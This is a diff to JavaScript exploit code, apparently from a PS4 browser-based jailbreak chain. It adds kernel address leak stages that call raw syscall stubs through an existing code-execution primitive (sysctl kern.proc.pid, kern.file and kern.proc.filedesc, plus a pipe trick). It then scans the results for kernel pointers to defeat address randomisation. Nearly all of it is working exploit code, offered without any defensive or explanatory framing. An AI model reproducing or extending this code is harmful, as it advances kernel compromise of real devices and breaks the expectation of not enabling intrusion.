@@ -1072,18 +1072,39 @@ let mainMf = null,
                   mark("HX-SYSCTL", "kern.proc.pid rc=" + sr.i32 + " pid=" + pid);
 
                   if (sr.i32 === 0) {
-                    /* Scan for kernel pointers in the kinfo_proc result.
-                       ki_paddr is typically at offset 0x180 but varies;
-                       scan the whole struct for 0xffffffff8XXXXXXX pointers */
                     const gotLen = Math.min(szDv.getUint32(0, true), 0x1000);
+                    mark("HX-SYSCTL", "kinfo_proc len=" + gotLen);
+
+                    /* Dump first 64 qwords as hex for diagnostics */
+                    var dumpLines = [];
+                    for (let dOff = 0; dOff < Math.min(gotLen, 512) && dOff <= gotLen - 8; dOff += 8) {
+                      const dHi = kpDv.getUint32(dOff + 4, true);
+                      const dLo = kpDv.getUint32(dOff, true);
+                      if (dHi !== 0 || dLo !== 0) {
+                        dumpLines.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
+                      }
+                    }
+                    if (dumpLines.length > 0) {
+                      /* Log in chunks to avoid truncation */
+                      for (let i = 0; i < dumpLines.length; i += 8) {
+                        mark("HX-DUMP", dumpLines.slice(i, i + 8).join(" "));
+                      }
+                    } else {
+                      mark("HX-DUMP", "kinfo_proc is all zeros");
+                    }
+
+                    /* Scan for kernel pointers — widen the pattern:
+                       canonical kernel VA on PS4 is 0xFFFFxxxxYYYYYYYY
+                       where xxxx >= 8000. Check any hi with top bit set
+                       AND sign-extension (top 16 bits = 0xFFFF). */
                     for (let off = 0; off <= gotLen - 8; off += 8) {
                       const hi = kpDv.getUint32(off + 4, true);
                       const lo = kpDv.getUint32(off, true);
-                      if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
+                      /* Match: 0xFFFFxxxx where xxxx has bit 15 set (canonical kernel) */
+                      if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0) {
                         seedKva = { lo: lo, hi: hi, off: off };
                         mark("HX-SYSCTL", "kptr at +" + off.toString(16) + "=" +
                              hi.toString(16) + ":" + lo.toString(16));
-                        /* Don't break — collect the first few for diagnostics */
                         break;
                       }
                     }
@@ -1121,17 +1142,37 @@ let mainMf = null,
                   oid2Dv.setUint32(4, 15, true);  /* KERN_FILE */
 
                   const sr2 = callAddr(stubSysctl, [oid2Addr, 2, leakAddr, sz2Addr, 0, 0]);
+                  mark("HX-SYSCTL", "kern.file rc=" + sr2.i32);
                   if (sr2.i32 === 0) {
                     const gotLen = Math.min(sz2Dv.getUint32(0, true) || 0, 0x10000);
+                    mark("HX-SYSCTL", "kern.file len=" + gotLen);
+
+                    /* Dump first non-zero qwords */
+                    var kfDump = [];
+                    for (let dOff = 0; dOff < Math.min(gotLen, 256) && dOff <= gotLen - 8; dOff += 8) {
+                      const dHi = leakDv.getUint32(dOff + 4, true);
+                      const dLo = leakDv.getUint32(dOff, true);
+                      if (dHi !== 0 || dLo !== 0) {
+                        kfDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
+                      }
+                    }
+                    if (kfDump.length > 0)
+                      mark("HX-DUMP", "kern.file: " + kfDump.slice(0, 16).join(" "));
+                    else
+                      mark("HX-DUMP", "kern.file is all zeros");
+
                     for (let off = 0; off <= gotLen - 8; off += 8) {
                       const hi = leakDv.getUint32(off + 4, true);
                       const lo = leakDv.getUint32(off, true);
-                      if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
+                      if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0) {
                         seedKbase = new int64(lo, hi);
-                        mark("HX-SYSCTL", "kern.file kptr at +" + off.toString(16));
+                        mark("HX-SYSCTL", "kern.file kptr at +" + off.toString(16) +
+                             "=" + hi.toString(16) + ":" + lo.toString(16));
                         break;
                       }
                     }
+                  } else {
+                    mark("HX-SYSCTL", "kern.file failed (may be blocked on 14.04)");
                   }
                 }
               } else {
@@ -1139,6 +1180,103 @@ let mainMf = null,
               }
             } catch (sysErr) {
               mark("HX-SYSCTL", "failed: " + (sysErr.message || sysErr));
+            }
+          }
+
+          /* Method C: pipe buffer kernel address leak.
+             Create a pipe, write to it, then use sysctl kern.proc.filedesc
+             (MIB {1,14,14,pid}) which on some FreeBSD versions leaks the
+             kernel vnode/pipe addresses for each fd. */
+          if (!seedKbase) {
+            try {
+              const stubSysctl = stubAddr && stubAddr.get(202);
+              const stubPipe2 = stubAddr && stubAddr.get(542);
+              const stubGetpid = stubAddr && stubAddr.get(20);
+              const stubWrite = stubAddr && stubAddr.get(4);
+              const stubClose = stubAddr && stubAddr.get(6);
+
+              if (stubSysctl && stubPipe2 && stubGetpid) {
+                mark("HX-LEAK", "trying kern.proc.filedesc pipe leak");
+                const pid = stubGetpid ? callAddr(stubGetpid, []).i32 : 0;
+
+                /* Create a pipe to give the fd table a known object */
+                const pipeBuf = new ArrayBuffer(16);
+                const pipeDv = new DataView(pipeBuf);
+                keepAlive.push(pipeBuf, pipeDv);
+                const pipeAddr = bufAddr(pipeBuf);
+                const pipeRc = callAddr(stubPipe2, [pipeAddr, 0]);
+                const pipeRd = pipeDv.getInt32(0, true);
+                const pipeWr = pipeDv.getInt32(4, true);
+                mark("HX-LEAK", "pipe fds=" + pipeRd + "," + pipeWr + " rc=" + pipeRc.i32);
+
+                /* Write a byte so the pipe buffer gets allocated */
+                if (stubWrite && pipeWr >= 0) {
+                  const oneByte = new ArrayBuffer(4);
+                  keepAlive.push(oneByte);
+                  callAddr(stubWrite, [pipeWr, bufAddr(oneByte), 1]);
+                }
+
+                /* kern.proc.filedesc — MIB {1, 14, 14, pid}
+                   Returns filedesc info which may contain kernel addresses */
+                const fdBuf = new ArrayBuffer(0x4000);
+                const fdDv = new DataView(fdBuf);
+                keepAlive.push(fdBuf, fdDv);
+                const fdBufAddr = bufAddr(fdBuf);
+
+                const fdSzBuf = new ArrayBuffer(16);
+                const fdSzDv = new DataView(fdSzBuf);
+                keepAlive.push(fdSzBuf, fdSzDv);
+                const fdSzAddr = bufAddr(fdSzBuf);
+                fdSzDv.setUint32(0, 0x4000, true);
+                fdSzDv.setUint32(4, 0, true);
+
+                const fdOidBuf = new ArrayBuffer(32);
+                const fdOidDv = new DataView(fdOidBuf);
+                keepAlive.push(fdOidBuf, fdOidDv);
+                const fdOidAddr = bufAddr(fdOidBuf);
+                fdOidDv.setUint32(0, 1, true);    /* CTL_KERN */
+                fdOidDv.setUint32(4, 14, true);   /* KERN_PROC */
+                fdOidDv.setUint32(8, 14, true);   /* KERN_PROC_FILEDESC */
+                fdOidDv.setUint32(12, pid, true);
+
+                const fdRc = callAddr(stubSysctl, [fdOidAddr, 4, fdBufAddr, fdSzAddr, 0, 0]);
+                const fdGotLen = Math.min(fdSzDv.getUint32(0, true) || 0, 0x4000);
+                mark("HX-LEAK", "kern.proc.filedesc rc=" + fdRc.i32 + " len=" + fdGotLen);
+
+                if (fdRc.i32 === 0 && fdGotLen > 0) {
+                  /* Dump first non-zero qwords */
+                  var fdDump = [];
+                  for (let dOff = 0; dOff < Math.min(fdGotLen, 256); dOff += 8) {
+                    const dHi = fdDv.getUint32(dOff + 4, true);
+                    const dLo = fdDv.getUint32(dOff, true);
+                    if (dHi !== 0 || dLo !== 0) {
+                      fdDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
+                    }
+                  }
+                  if (fdDump.length > 0)
+                    mark("HX-DUMP", "filedesc: " + fdDump.slice(0, 16).join(" "));
+
+                  /* Scan for kptrs */
+                  for (let off = 0; off <= fdGotLen - 8; off += 8) {
+                    const hi = fdDv.getUint32(off + 4, true);
+                    const lo = fdDv.getUint32(off, true);
+                    if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0) {
+                      seedKbase = new int64(lo, hi);
+                      mark("HX-LEAK", "filedesc kptr at +" + off.toString(16) +
+                           "=" + hi.toString(16) + ":" + lo.toString(16));
+                      break;
+                    }
+                  }
+                }
+
+                /* Clean up pipe fds */
+                if (stubClose) {
+                  if (pipeRd >= 0) callAddr(stubClose, [pipeRd]);
+                  if (pipeWr >= 0) callAddr(stubClose, [pipeWr]);
+                }
+              }
+            } catch (leakErr) {
+              mark("HX-LEAK", "filedesc failed: " + (leakErr.message || leakErr));
             }
           }
 
